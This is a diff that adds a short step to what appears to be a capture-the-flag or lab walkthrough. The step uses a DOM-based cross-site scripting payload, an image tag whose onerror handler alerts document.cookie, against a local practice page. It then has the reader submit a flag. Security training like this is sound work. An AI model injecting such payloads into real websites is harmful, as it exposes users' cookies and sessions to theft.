@@ -40,3 +40,13 @@
 #Click OK
 #If the task does not complete automatically, open http://192.168.100.11/status and submit the flag on the platform
 ```
+
+## 11.5
+```bash
+#Open http://192.168.100.11/dom/ in the browser
+#Enter the following payload in the favourite fruit field:
+<img src="nonexistenterror" onerror="alert(document.cookie)">
+#Click Poll! (an alert displaying the test cookie appears)
+#Click OK
+#If the task does not complete automatically, open http://192.168.100.11/status and submit the flag on the platform
+```
